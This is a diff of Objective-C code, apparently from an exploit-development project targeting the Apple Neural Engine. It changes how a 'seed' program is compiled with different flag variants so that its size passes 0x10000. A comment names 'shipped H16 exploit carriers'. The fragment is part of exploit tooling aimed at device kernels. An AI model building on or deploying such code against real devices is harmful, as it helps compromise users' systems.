@@ -1617,25 +1617,30 @@ int krw_ane_compile_seed(const char *outDirPath) {
             return size;
         };
 
+        // `h18g` is not a recognized target on-device (rc=22 "Invalid target
+        // name"), and the in-process compiler reports
+        // `supports_bonded_networks=false` for h15g/h16g/h18, so bonded
+        // procedures cannot be emitted here at all. The shipped H16 exploit
+        // carriers are themselves `--fdisable-bonded-networks=true`
+        // (single-flavor), i.e. two procedures were never required. The only
+        // remaining size lever is the documented debug flag, which grows the
+        // program by exactly one 0x4000 page (0x10000 -> 0x14000).
         NSArray<NSDictionary *> *variants = @[
             @{},
+            @{@"CompileANEProgramForDebugging": @YES},
+            @{@"CompileANEProgramForDebugging": @YES, @"DebugMask": @0xffffffff},
             @{@"DisableBondedNetworks": @NO},
             @{@"EnableNonbondedNetworks": @YES},
-            @{@"DisableBondedNetworks": @NO, @"EnableNonbondedNetworks": @YES},
-            @{@"DisableBondedNetworks": @NO, @"EnableNonbondedNetworks": @YES,
-              @"EnableWorkStealingForBondedNetworks": @NO},
-            @{@"disable-bonded-networks": @NO,
-              @"enable-nonbonded-networks": @YES,
-              @"enable-work-stealing-for-bonded-networks": @NO},
             @{@"DisableBondedNetworks": @NO, @"EnableBondedNetworks": @YES,
-              @"EnableNonbondedNetworks": @YES,
-              @"EnableWorkStealingForBondedNetworks": @NO},
+              @"EnableNonbondedNetworks": @YES},
         ];
         NSDictionary *winner = nil;
+        unsigned long long winSize = 0;
         for (NSDictionary *extra in variants) {
-            if (compileTarget(@"h18g", extra) > 0x10000) {
+            unsigned long long sz = compileTarget(@"h18", extra);
+            if (sz > 0x10000 && sz > winSize) {
                 winner = extra;
-                break;
+                winSize = sz;
             }
         }
         [report appendFormat:@"winner=%@\n",
